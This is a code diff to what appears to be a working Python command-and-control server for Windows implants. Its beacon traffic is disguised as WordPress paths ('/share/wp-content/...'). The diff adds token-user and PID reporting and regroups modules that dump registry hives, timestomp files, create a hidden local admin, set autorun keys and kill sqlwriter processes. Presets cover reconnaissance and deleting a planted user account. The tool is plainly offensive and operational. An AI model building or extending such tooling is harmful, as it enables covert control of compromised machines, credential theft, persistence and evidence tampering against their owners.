@@ -205,15 +205,17 @@ DEBUG_C2_PATHS = False
 _LAST_DEBUG_REQUEST_AT = {}
 
 MODULE_DESC = {
+    'whoami':'return token user',
+    'pid':'current process id',
+    'hostname':'get computer name',
+    'tokeninfo':'check if token is elevated',
     'pipes':     'exec commands and capture output',
-    'kill':      'attempt suicide',
     'dumphives': 'dump registry hives',
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
     'runkey':     'create autorun key in registry',
-    'tokeninfo':'check if token is elevated',
-    'pid':'current process id',
-    'hostname':'get computer name',
+    'kill':'commit suicide',
+    'killall':'kill all sqlwriter processes',
 }
 
 PRESETS = {
@@ -230,7 +232,6 @@ PRESETS = {
     'shares': 'net share',
     'arp': 'arp -a',
     'av': 'sc query Windefend',
-    'whoami': 'whoami',
     'priv': 'whoami /priv',
     'ls':'dir',
     'time':'time /t & date /t',
@@ -252,7 +253,6 @@ PRESETS = {
     'clean:tasks':'if exist "C:\\ProgramData\\Tasks" rmdir /s /q "C:\\ProgramData\\Tasks"',
     'clean:user':'net user LocalSvc /delete',
     'pskill':'taskkill /PID',
-    'sql:kill':'taskkill /F /IM sqlwriter.exe',
     'sql:list':'tasklist /FI "IMAGENAME eq sqlwriter.exe"',
 
     'svc:list':'sc query type= service state= all',
@@ -332,6 +332,7 @@ class Session:
         self.os = ''
         self.boot = ''
         self.locale = ''
+        self.pid = ''
         self.loaded_modules = set()
         self.cmd_capable = pipe_tag is not None
 
@@ -375,6 +376,9 @@ def _extract_results_tag(path):
     if tag is not None:
         return tag
     tag = _extract_pipe_tag(path, '/share/wp-content/plugins')
+    if tag is not None:
+        return tag
+    tag = _extract_pipe_tag(path, '/share/wp-content/blog')
     if tag is not None:
         return tag
     return _extract_pipe_tag(path, '/share/wp-content/sites/1')
@@ -701,6 +705,32 @@ def _parse_fingerprint(session, output):
     except Exception:
         pass
 
+
+_WHOAMI_ERR = frozenset({'OPN', 'GTI', 'LKP'})
+
+
+def _apply_module_beacon_fields(session, path, decoded):
+    """Fill Host / User / PID from module POST bodies; whoami puts full DOMAIN\\user in User only."""
+    if not session or not decoded:
+        return
+    raw = decoded.strip()
+    if not raw:
+        return
+    try:
+        if path == '/share/wp-content/blog' or path.startswith('/share/wp-content/blog/'):
+            if raw in _WHOAMI_ERR:
+                return
+            session.domain = ''
+            session.user = raw
+        elif path.startswith('/share/wp-content/sites/'):
+            session.hostname = raw
+        elif path.startswith('/share/wp-content/plugins'):
+            if raw.isdigit():
+                session.pid = raw
+    except Exception:
+        pass
+
+
 class C2Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
         pipe_tag = _extract_pipe_tag(self.path, PIPES_PATH)
@@ -889,6 +919,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             elif self.path.startswith('/share/wp-content/plugins'):
                 val = display.strip()
                 display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
+            elif self.path == '/share/wp-content/blog' or self.path.startswith('/share/wp-content/blog/'):
+                val = display.strip()
+                display = f'[grey58]Token user: [/grey58][plum2]{val}[/plum2]'
             elif self.path.startswith('/share/wp-content/sites/'):
                 val = display.strip()
                 display = f'[grey58]Hostname: [/grey58][plum2]{val}[/plum2]'
@@ -903,6 +936,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     session.cmd_capable = True
                     session.loaded_modules.add('pipes')
                 if decoded:
+                    _apply_module_beacon_fields(session, self.path, decoded)
                     _parse_fingerprint(session, decoded)
                 w = console.width
                 log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
@@ -1032,6 +1066,7 @@ def command_input_thread():
                 table.add_column("Host", style="grey58")
                 table.add_column("Domain", style="grey50")
                 table.add_column("User", style="grey74")
+                table.add_column("PID", style="plum2", justify="right")
                 table.add_column("OS", style="grey58")
                 table.add_column("Boot", style="grey50")
                 table.add_column("Locale", style="grey74")
@@ -1057,6 +1092,7 @@ def command_input_thread():
                         s.hostname or '-',
                         s.domain or '-',
                         s.user or '-',
+                        s.pid or '-',
                         s.os or '-',
                         s.boot or '-',
                         s.locale or '-',
@@ -1193,13 +1229,29 @@ def command_input_thread():
                 else:
                     table = Table(border_style="grey35", header_style="grey50")
                     table.add_column("Module", style="sky_blue2")
-                    table.add_column("File", style="grey74")
+                    table.add_column("Binary", style="grey74")
                     table.add_column("Size", style="grey58", justify="right")
-                    table.add_column("Description", style="grey74")
-                    for name, path in sorted(MODULES.items()):
+                    table.add_column("Description", style="grey58")
+                    DATA_MODULES = ['pid', 'hostname', 'tokeninfo', 'whoami']
+                    ADMIN_MODULES = ['dumphives', 'newadmin', 'runkey']
+                    KILL_MODULES = ['kill', 'killall']
+                    UTIL_MODULES = ['pipes', 'stomp']
+                    priority = [n for n in (DATA_MODULES + ADMIN_MODULES + KILL_MODULES + UTIL_MODULES) if n in MODULES]
+                    for name in priority + sorted(set(MODULES.keys()) - set(priority)):
+                        path = MODULES[name]
                         sz = os.path.getsize(path)
                         desc = MODULE_DESC.get(name, '')
-                        table.add_row(name, os.path.basename(path), f"{sz} bytes", desc)
+                        style = "sky_blue2"
+                        if name in DATA_MODULES:
+                            style = "plum2"
+                        elif name in ADMIN_MODULES:
+                            style = "light_goldenrod1"
+                        elif name in KILL_MODULES:
+                            style = "red3"
+                        elif name in UTIL_MODULES:
+                            style = "grey93"
+
+                        table.add_row(f"[{style}]{name}[/{style}]", os.path.basename(path), f"{sz} bytes", desc)
                     console.print(table)
                 continue
 
